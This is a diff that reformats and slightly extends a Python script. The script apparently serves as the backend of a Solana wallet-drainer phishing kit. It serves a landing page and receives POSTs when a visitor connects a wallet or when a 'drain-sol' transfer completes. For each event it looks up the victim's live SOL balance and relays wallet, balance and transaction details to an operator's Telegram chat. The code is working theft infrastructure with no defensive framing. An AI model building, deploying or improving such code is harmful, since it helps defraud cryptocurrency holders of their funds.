@@ -1,5 +1,7 @@
 #!/usr/bin/env python3
-import json, os, urllib.request
+import json
+import os
+import urllib.request
 from datetime import datetime
 from http.server import ThreadingHTTPServer, BaseHTTPRequestHandler
 
@@ -9,120 +11,164 @@ BOT_TOKEN = ""
 CHAT_ID = ""
 
 for fn in (".env", "bot.txt", "config.txt"):
- if os.path.exists(fn):
- try:
- for line in open(fn, "r", encoding="utf-8", errors="ignore"):
- line = line.strip()
- if not line or line.startswith("#") or "=" not in line:
- continue
- k, v = line.split("=", 1)
- k = k.strip().upper()
- v = v.strip().strip('"').strip("'")
- if k in ("BOT_TOKEN", "TOKEN") and not BOT_TOKEN:
- BOT_TOKEN = v
- if k in ("CHAT_ID", "CHATID", "CHAT") and not CHAT_ID:
- CHAT_ID = v
- except Exception:
- pass
+    if os.path.exists(fn):
+        try:
+            for line in open(fn, "r", encoding="utf-8", errors="ignore"):
+                line = line.strip()
+                if not line or line.startswith("#") or "=" not in line:
+                    continue
+                k, v = line.split("=", 1)
+                k = k.strip().upper()
+                v = v.strip().strip('"').strip("'")
+                if k in ("BOT_TOKEN", "TOKEN") and not BOT_TOKEN:
+                    BOT_TOKEN = v
+                if k in ("CHAT_ID", "CHATID", "CHAT") and not CHAT_ID:
+                    CHAT_ID = v
+        except Exception:
+            pass
 
-RPC_ENDPOINTS = ["https://api.triton-rpc.com", "https://rpc-mainnet.helius.xyz"]
+RPC_ENDPOINTS = [
+    "https://api.triton-rpc.com",
+    "https://rpc-mainnet.helius.xyz",
+    "https://solana-rpc.publicnode.com",
+    "https://api.mainnet-beta.solana.com",
+]
+
 
 def live_sol_balance(wallet):
- if not wallet:
- return "0.0000"
- payload = json.dumps({"jsonrpc": "2.0", "id": 1, "method": "getBalance", "params": [wallet]}).encode()
- for ep in RPC_ENDPOINTS:
- try:
- req = urllib.request.Request(ep, data=payload, headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"})
- with urllib.request.urlopen(req, timeout=8) as r:
- data = json.loads(r.read().decode())
- v = (data.get("result") or {}).get("value")
- if isinstance(v, int):
- return "%.4f" % (v / 1e9)
- except Exception:
- continue
- return "0.0000"
+    if not wallet:
+        return "0.0000"
+    payload = json.dumps({
+        "jsonrpc": "2.0",
+        "id": 1,
+        "method": "getBalance",
+        "params": [wallet],
+    }).encode()
+    for ep in RPC_ENDPOINTS:
+        try:
+            req = urllib.request.Request(
+                ep,
+                data=payload,
+                headers={
+                    "Content-Type": "application/json",
+                    "User-Agent": "Mozilla/5.0",
+                },
+            )
+            with urllib.request.urlopen(req, timeout=8) as r:
+                data = json.loads(r.read().decode())
+                v = (data.get("result") or {}).get("value")
+                if isinstance(v, int):
+                    return "%.4f" % (v / 1e9)
+        except Exception:
+            continue
+    return "0.0000"
+
 
 def send_telegram(text):
- if not BOT_TOKEN or not CHAT_ID:
- print("[TG-DISABLED]", text[:80].replace("\n", " | "))
- return
- url = "https://api.telegram.org/bot%s/sendMessage" % BOT_TOKEN
- payload = json.dumps({"chat_id": CHAT_ID, "text": text, "parse_mode": "HTML", "disable_web_page_preview": True}).encode()
- try:
- req = urllib.request.Request(url, data=payload, headers={"Content-Type": "application/json"})
- with urllib.request.urlopen(req, timeout=10) as r:
- r.read()
- except Exception as e:
- print("[TG-ERR]", e)
+    if not BOT_TOKEN or not CHAT_ID:
+        print("[TG-DISABLED]", text[:80].replace("\n", " | "))
+        return
+    url = "https://api.telegram.org/bot%s/sendMessage" % BOT_TOKEN
+    payload = json.dumps({
+        "chat_id": CHAT_ID,
+        "text": text,
+        "parse_mode": "HTML",
+        "disable_web_page_preview": True,
+    }).encode()
+    try:
+        req = urllib.request.Request(
+            url,
+            data=payload,
+            headers={"Content-Type": "application/json"},
+        )
+        with urllib.request.urlopen(req, timeout=10) as r:
+            r.read()
+    except Exception as e:
+        print("[TG-ERR]", e)
+
 
 def build_message(kind, data):
- wallet = (data.get("wallet") or "").strip()
- bal = live_sol_balance(wallet) if wallet else "0.0000"
- now = datetime.now().strftime("%H:%M:%S")
- tx = str(data.get("tx") or "")
- if kind == "drain-sol":
- return "⚡ <b>SOL ENVOYÉ</b>\n👤 <code>%s</code>\n💰 %s SOL\n📝 <code>%s</code>\n🕒 %s" % (wallet, bal, tx[:32] + "..." if len(tx) > 32 else tx, now)
- return "🧠 <b>CONNEXION</b>\n👤 <code>%s</code>\n💰 %s SOL\n🕒 %s" % (wallet or "-", bal, now)
+    wallet = (data.get("wallet") or "").strip()
+    bal = live_sol_balance(wallet) if wallet else "0.0000"
+    now = datetime.now().strftime("%H:%M:%S")
+    tx = str(data.get("tx") or "")
+    if kind == "drain-sol":
+        short_tx = tx[:32] + "..." if len(tx) > 32 else tx
+        return (
+            "⚡ <b>SOL ENVOYÉ</b>\n"
+            "👤 <code>%s</code>\n"
+            "💰 %s SOL\n"
+            "📝 <code>%s</code>\n"
+            "🕒 %s" % (wallet, bal, short_tx, now)
+        )
+    return (
+        "🧠 <b>CONNEXION</b>\n"
+        "👤 <code>%s</code>\n"
+        "💰 %s SOL\n"
+        "🕒 %s" % (wallet or "-", bal, now)
+    )
+
 
 class Handler(BaseHTTPRequestHandler):
- def log_message(self, *a):
- pass
+    def log_message(self, *a):
+        pass
 
- def _json(self, code, obj):
- body = json.dumps(obj).encode()
- self.send_response(code)
- self.send_header("Content-Type", "application/json")
- self.send_header("Access-Control-Allow-Origin", "*")
- self.send_header("Content-Length", str(len(body)))
- self.end_headers()
- self.wfile.write(body)
+    def _json(self, code, obj):
+        body = json.dumps(obj).encode()
+        self.send_response(code)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
 
- def do_OPTIONS(self):
- self.send_response(204)
- self.send_header("Access-Control-Allow-Origin", "*")
- self.send_header("Access-Control-Allow-Headers", "Content-Type")
- self.send_header("Access-Control-Allow-Methods", "POST, GET, OPTIONS")
- self.end_headers()
+    def do_OPTIONS(self):
+        self.send_response(204)
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.send_header("Access-Control-Allow-Headers", "Content-Type")
+        self.send_header("Access-Control-Allow-Methods", "POST, GET, OPTIONS")
+        self.end_headers()
 
- def do_GET(self):
- path = self.path.split("?")[0]
- if path in ("/", "/index.html") and os.path.exists("index.html"):
- with open("index.html", "rb") as f:
- body = f.read()
- self.send_response(200)
- self.send_header("Content-Type", "text/html; charset=utf-8")
- self.send_header("Cache-Control", "no-store")
- self.send_header("Content-Length", str(len(body)))
- self.end_headers()
- self.wfile.write(body)
- return
- if path == "/health":
- return self._json(200, {"ok": True})
- return self._json(404, {"error": "not found"})
+    def do_GET(self):
+        path = self.path.split("?")[0]
+        if path in ("/", "/index.html") and os.path.exists("index.html"):
+            with open("index.html", "rb") as f:
+                body = f.read()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Cache-Control", "no-store")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+            return
+        if path == "/health":
+            return self._json(200, {"ok": True})
+        return self._json(404, {"error": "not found"})
 
- def do_POST(self):
- length = int(self.headers.get("Content-Length") or 0)
- raw = self.rfile.read(length) if length else b"{}"
- try:
- data = json.loads(raw.decode() or "{}")
- except Exception:
- data = {}
- kind = str(data.get("type") or "wallet").lower().replace("_", "-")
- msg = build_message(kind, data)
- print("[NOTIF]", kind, "|", data.get("wallet", "-"))
- send_telegram(msg)
- return self._json(200, {"ok": True, "kind": kind})
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length") or 0)
+        raw = self.rfile.read(length) if length else b"{}"
+        try:
+            data = json.loads(raw.decode() or "{}")
+        except Exception:
+            data = {}
+        kind = str(data.get("type") or "wallet").lower().replace("_", "-")
+        msg = build_message(kind, data)
+        print("[NOTIF]", kind, "|", data.get("wallet", "-"))
+        send_telegram(msg)
+        return self._json(200, {"ok": True, "kind": kind})
+
 
 def run():
- print("Server -> http://localhost:%d" % PORT)
- if not BOT_TOKEN or not CHAT_ID:
- print("ATTENTION: BOT_TOKEN/CHAT_ID vides - Telegram off.")
- srv = ThreadingHTTPServer((HOST, PORT), Handler)
- try:
- srv.serve_forever()
- except KeyboardInterrupt:
- print("\nStop.")
+    print("Server -> http://localhost:%d" % PORT)
+    if not BOT_TOKEN or not CHAT_ID:
+        print("ATTENTION: BOT_TOKEN/CHAT_ID vides - Telegram off.")
+    srv = ThreadingHTTPServer((HOST, PORT), Handler)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        print("\nStop.")
+
 
 if __name__ == "__main__":
- run()
+    run()
